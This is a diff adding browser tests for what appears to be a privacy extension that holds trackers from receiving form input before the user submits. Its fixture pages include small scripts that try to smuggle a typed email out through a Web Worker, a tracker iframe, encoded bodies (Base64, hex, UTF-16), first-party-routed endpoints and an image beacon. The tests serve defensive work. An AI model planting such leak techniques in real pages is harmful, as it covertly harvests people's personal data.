@@ -390,6 +390,192 @@ describe("the site switch", () => {
   });
 });
 
+describe("typing passed on for something else to send", () => {
+  /** A worker that sends a tracker, and an unlisted site, what it is told. */
+  const RELAY_WORKER = `const url = URL.createObjectURL(new Blob([\`onmessage = async ({ data }) => {
+    const send = (to, body) => fetch(to, { method: "POST", mode: "no-cors", body })
+      .then(() => "sent", () => "held");
+    postMessage([await send("${TRACKER}", btoa(data.mail)), await send("${UNLISTED}", data.mail)]);
+  }\`]));
+  const relay = new Worker(url);
+  window.tellWorker = (mail) => new Promise((resolve) => {
+    relay.onmessage = ({ data }) => resolve(data);
+    relay.postMessage({ mail });
+  });`;
+
+  it("pauses a worker's uploads to trackers, and nothing else, until Submit", async () => {
+    const page = await open(
+      `<form onsubmit="return false"><input id="e" type="email"><button>Send</button></form>
+       <script>${RELAY_WORKER}</script>`,
+    );
+    const tell = (mail: string) =>
+      page.evaluate(
+        (text) =>
+          (window as unknown as { tellWorker(mail: string): Promise<string[]> }).tellWorker(text),
+        mail,
+      );
+    expect(await tell(EMAIL)).toEqual(["sent", "sent"]);
+    await type(page, "#e", EMAIL);
+    expect(await tell("nothing typed")).toEqual(["sent", "sent"]);
+    expect(await tell(EMAIL)).toEqual(["held", "sent"]);
+    await page.locator("button").click();
+    await page.waitForTimeout(300);
+    expect(await tell(EMAIL)).toEqual(["sent", "sent"]);
+  });
+
+  it("keeps a worker's messages whole and in order", async () => {
+    const page = await open('<form><input id="e" type="email"></form>');
+    await type(page, "#e", EMAIL);
+    const got = await page.evaluate(async (email) => {
+      const { port1, port2 } = new MessageChannel();
+      const heard: unknown[] = [];
+      const done = new Promise<void>((resolve) => {
+        port2.onmessage = ({ data }) => {
+          heard.push(data.n ?? (data as ArrayBuffer).byteLength);
+          if (heard.length === 3) {
+            resolve();
+          }
+        };
+      });
+      const first = { n: 1, email };
+      port1.postMessage(first);
+      first.n = 99;
+      const bytes = new ArrayBuffer(8);
+      port1.postMessage(bytes, [bytes]);
+      port1.postMessage({ n: 3 });
+      await done;
+      return { heard, left: bytes.byteLength };
+    }, EMAIL);
+    expect(got).toEqual({ heard: [1, 8, 3], left: 0 });
+  });
+
+  /** Open a shop with a tracker's own frame in it, which sends home what it is told. */
+  async function openWithTrackerFrame(): Promise<(text: string) => Promise<string>> {
+    const frameAddress = "https://idsync.rlcdn.com/frame.html";
+    browser.pages.set(
+      frameAddress,
+      `<script>onmessage = async ({ data, source }) => {
+        const sent = await fetch("/sync", { method: "POST", body: data })
+          .then(() => "sent", () => "held");
+        source.postMessage(sent, "*");
+      };</script>`,
+    );
+    const page = await open(
+      `<form onsubmit="return false"><input id="e" type="email"><button>Send</button></form>
+       <iframe id="t" src="${frameAddress}"></iframe>`,
+    );
+    const tell = (text: string) =>
+      page.evaluate(
+        (told) =>
+          new Promise<string>((resolve) => {
+            addEventListener("message", ({ data }) => resolve(data), { once: true });
+            (document.querySelector("#t") as HTMLIFrameElement).contentWindow?.postMessage(
+              told,
+              "*",
+            );
+          }),
+        text,
+      );
+    return Object.assign(tell, { page });
+  }
+
+  it("holds what a tracker's own frame was told, until Submit", async () => {
+    const tell = await openWithTrackerFrame();
+    const { page } = tell as unknown as { page: Page };
+    expect(await tell(EMAIL)).toBe("sent");
+    await type(page, "#e", EMAIL);
+    expect(await tell("page seen")).toBe("sent");
+    expect(await tell(btoa(EMAIL))).toBe("held");
+    expect(await tell(EMAIL)).toBe("held");
+    const popup = await browser.openPopup(page);
+    expect(await popup.locator("body").textContent()).toContain("Email address");
+    await popup.close();
+    await page.bringToFront();
+    await page.locator("button").click();
+    await page.waitForTimeout(300);
+    expect(await tell(EMAIL)).toBe("sent");
+  });
+});
+
+describe("other ways of hiding and typing", () => {
+  it("holds rarer disguises: double Base64, hex, backwards, codes and UTF-16", async () => {
+    const page = await open('<form><input id="e" type="email"></form>');
+    await type(page, "#e", EMAIL);
+    const disguised = {
+      "Base64 twice": btoa(btoa(`{"mail":"${EMAIL}"}`)),
+      hex: Buffer.from(EMAIL).toString("hex"),
+      backwards: [...EMAIL].reverse().join(""),
+      "character codes": JSON.stringify([...Buffer.from(EMAIL)]),
+      "escaped characters": EMAIL.replace("@", "\\u0040"),
+      "UTF-16": Buffer.from(EMAIL, "utf16le").toString("latin1"),
+    };
+    for (const [name, body] of Object.entries(disguised)) {
+      expect([name, await sends(page, TRACKER, body)]).toEqual([name, false]);
+    }
+    expect(await sends(page, TRACKER, btoa(btoa('{"mail":"none"}')))).toBe(true);
+  });
+
+  it("holds a tracker routed through the site's own address, not the site's own requests", async () => {
+    const page = await open('<form><input id="e" type="email"></form>');
+    await type(page, "#e", EMAIL);
+    const own = "https://metrics.shop.example";
+    expect(await sends(page, `${own}/g/collect?v=2&tid=G-ABC123`, `ep.mail=${EMAIL}`)).toBe(false);
+    expect(await sends(page, `${own}/g/collect?v=2&tid=G-ABC123`, "en=scroll")).toBe(true);
+    expect(await sends(page, "https://shop.example/tr?id=123&ev=Lead", EMAIL)).toBe(false);
+    expect(await sends(page, "https://shop.example/tr", EMAIL)).toBe(true);
+    expect(await sends(page, "https://shop.example/api/check-email", EMAIL)).toBe(true);
+  });
+
+  it("holds what is typed in a rich text editor until a chat box sends it", async () => {
+    const page = await open(
+      `<div id="chat" contenteditable="true"></div><script>
+        chat.addEventListener("keydown", (event) => {
+          if (event.key === "Enter") { event.preventDefault(); chat.textContent = ""; }
+        });
+      </script>`,
+    );
+    const words = "please send this to my new address";
+    await type(page, "#chat", words);
+    expect(await sends(page, TRACKER, words)).toBe(false);
+    await page.keyboard.press("Enter");
+    await page.waitForTimeout(400);
+    expect(await sends(page, TRACKER, words)).toBe(true);
+  });
+
+  it("leaves a document that was already written alone", async () => {
+    const page = await open(
+      `<div id="doc" contenteditable="true">${"An old text. ".repeat(40)}</div>`,
+    );
+    await type(page, "#doc", "one more sentence here");
+    expect(await sends(page, TRACKER, "one more sentence here")).toBe(true);
+  });
+
+  it("holds what is typed in a closed shadow root, until its button is pressed", async () => {
+    const page = await open(
+      `<div id="host" style="display:block"></div><script>
+        host.attachShadow({ mode: "closed" }).innerHTML =
+          '<form onsubmit="return false"><input type="email" style="width:200px;height:30px">' +
+          '<button style="width:100px;height:30px">Send</button></form>';
+      </script>`,
+    );
+    const box = await page.locator("#host").boundingBox();
+    const { x, y } = box ?? { x: 0, y: 0 };
+    await page.mouse.click(x + 50, y + 15);
+    await page.keyboard.type(EMAIL, { delay: 10 });
+    await page.waitForTimeout(300);
+    expect(await sends(page, TRACKER, EMAIL)).toBe(false);
+    // As an address written in HTML, only Chrome's network rules can see it.
+    await page.evaluate((address) => {
+      document.body.insertAdjacentHTML("beforeend", `<img alt="" src="${address}">`);
+    }, `${TRACKER}?e=${EMAIL}`);
+    await page.waitForTimeout(200);
+    expect(browser.arrived).toEqual([]);
+    await page.mouse.click(x + 250, y + 15);
+    await page.waitForTimeout(300);
+    expect(await sends(page, TRACKER, EMAIL)).toBe(true);
+  });
+});
+
 describe("cost", () => {
   it("doesn't wake the service worker on a page where nothing is typed", async () => {
     const page = await open("<p>News</p><iframe srcdoc='an ad'></iframe><button>OK</button>");
